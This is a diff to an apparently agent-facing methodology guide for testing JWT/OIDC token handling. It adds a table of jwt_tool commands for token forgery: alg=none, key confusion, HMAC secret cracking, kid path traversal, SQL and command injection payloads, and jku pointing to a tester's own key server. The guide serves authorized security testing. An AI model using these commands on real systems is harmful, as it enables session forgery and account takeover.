@@ -116,13 +116,6 @@ JWT/OIDC failures often enable token forgery, token confusion, cross-service acc
 5. **Mutate components** - Headers (alg, kid, jku/x5u/jwk), claims (iss/aud/azp/sub/exp), signatures
 6. **Verify enforcement** - What is actually checked vs assumed
 
-## Validation
-
-1. Show forged or cross-context token acceptance (wrong alg, wrong audience/issuer, or attacker-signed JWKS)
-2. Demonstrate access token vs ID token confusion at an API
-3. Prove refresh token reuse without rotation detection or revocation
-4. Confirm header abuse (kid/jku/x5u/jwk) leading to key selection under attacker control
-5. Provide owner vs non-owner evidence with identical requests differing only in token context
 
 ## False Positives
 
@@ -131,12 +124,6 @@ JWT/OIDC failures often enable token forgery, token confusion, cross-service acc
 - Short-lived tokens with rotation and revocation on logout
 - ID token not accepted by APIs that require access tokens
 
-## Impact
-
-- Account takeover and durable session persistence
-- Privilege escalation via claim manipulation or cross-service acceptance
-- Cross-tenant or cross-application data access
-- Token minting by attacker-controlled keys or endpoints
 
 ## Pro Tips
 
@@ -153,13 +140,10 @@ JWT/OIDC failures often enable token forgery, token confusion, cross-service acc
 
 ## Tooling
 
-- `jwt_tool -t <url> -rh "Authorization: Bearer <token>" -M at` runs the
-  full attack matrix (alg=none, RS→HS confusion, kid injection, claim
-  edits) and reports which mutations the server still accepts.
-- `jwt_tool <token> -C -d <wordlist>` brute-forces HMAC secrets when an
-  HS-family signature is in use.
-- Use `jwt_tool` to mint a token under a key you control once you find an
-  acceptance path (kid/jku/x5u/jwk), then replay via `repeat_request`.
+`jwt_tool` (in the sandbox) for every row below; `pyjwt` and `cryptography`
+in Python when you need a custom token. Once a forged token works, replay it
+with `repeat_request` (`modifications={"headers": {"Authorization": "Bearer <forged>"}}`)
+so the exchange is captured for the report.
 
 ## Probe → signal (JWT)
 
@@ -167,13 +151,18 @@ Decode first: `jwt_tool <token>` (header `alg`, `kid`, `jku`, `x5u`, claims, `ex
 
 | Probe | Command / change | Vulnerable signal |
 |---|---|---|
-| Signature not verified | change a claim, keep the signature: `jwt_tool <t> -T` | accepted |
-| `alg: none` | `jwt_tool <t> -X a` | accepted |
-| Weak HMAC secret | `jwt_tool <t> -C -d /opt/wordlists/passwords/jwt-secrets.txt` or `john --format=HMAC-SHA256` | secret recovered → forge any user |
-| RS→HS key confusion | `jwt_tool <t> -X k -pk public.pem` (public key from `/jwks.json`, `/.well-known/jwks.json`, TLS cert) | HS256 token signed with the public key accepted |
-| `kid` injection | `kid: ../../../../dev/null` (sign with empty key), `kid: x' UNION SELECT 'secret'--` | accepted / SQLi |
-| `jku`/`x5u` | point to your JWKS (`jwt_tool -X s`) | server fetches your key → forged token accepted |
+| Signature not verified | change a claim, keep the signature: `jwt_tool <t> -I -pc sub -pv <B_sub>` (no `-S`; `-T` is interactive, do not use it) | accepted |
+| `alg: none` | `jwt_tool <t> -X a` (emits `none`, `None`, `NONE`, `nOnE`) | accepted |
+| Signature stripped | `jwt_tool <t> -X n` (null signature) | accepted |
+| Blank HMAC key | `jwt_tool <t> -X b` | accepted |
+| Psychic signature (Java 15-18 ECDSA, CVE-2022-21449) | `jwt_tool <t> -X p` on `ES256/384/512` tokens | `r=s=0` signature accepted |
+| Weak HMAC secret | `jwt_tool <t> -C -d /opt/wordlists/passwords/jwt-secrets.txt`, or `john --wordlist=/opt/wordlists/passwords/jwt-secrets.txt --format=HMAC-SHA256 t.txt` | secret recovered → forge any user |
+| RS→HS key confusion | `jwt_tool <t> -X k -pk public.pem` (public key from `/jwks.json`, `/.well-known/jwks.json`, TLS cert; no JWKS published? two RS256 tokens let you derive it: the sig2n technique, `gcd(s1^e - m1, s2^e - m2)` in Python) | HS256 token signed with the public key accepted |
+| `kid` path | `jwt_tool <t> -I -hc kid -hv ../../../../../../dev/null -S hs256 -p ""` | accepted: key read from a file you chose |
+| `kid` injection | `kid: x' UNION SELECT 'baz'-- -` then `-S hs256 -p baz`; `kid: $(id)` | accepted / SQLi / command error |
+| `jku`/`x5u` | first point it at an interactsh URL: a fetch proves the server follows it (SSRF at minimum); then `jwt_tool <t> -X s -ju https://<your server>/jwks.json` | your key fetched and the forged token accepted |
 | Embedded `jwk` | `jwt_tool <t> -X i` | self-signed token accepted |
+| Whole matrix | `jwt_tool -t https://t/api/me -rh "Authorization: Bearer <t>" -M at -cv "<value only in A's /me>"` | rows marked as accepted; re-check each by hand |
 | Claims | `exp` far past, missing `aud`/`iss` checks, token from another app/tenant | accepted |
 | Revocation | use token after logout / password change | still valid |
 
@@ -201,12 +190,9 @@ Decode first: `jwt_tool <token>` (header `alg`, `kid`, `jku`, `x5u`, claims, `ex
 
 - Forged/altered token and an authenticated request returning a **different** account's data (your second account), with the original token as baseline.
 - For secret cracking: the recovered secret's first/last characters only, and a forged token for your own second account.
+- Name the binding that failed (alg, kid/jku/x5u/jwk key selection, `aud`/`iss`, ID-vs-access token, refresh rotation) and keep both requests identical except for the token.
 
 ## Triage reality
 
 - Low/informative: tokens without `exp` but revoked server-side, long-lived sessions alone, username enumeration on login.
 - Critical: signature bypass, cracked secret, key confusion, forging another user's session.
-
-## Summary
-
-Verification must bind the token to the correct issuer, audience, key, and client context on every acceptance path. Any missing binding enables forgery or confusion.
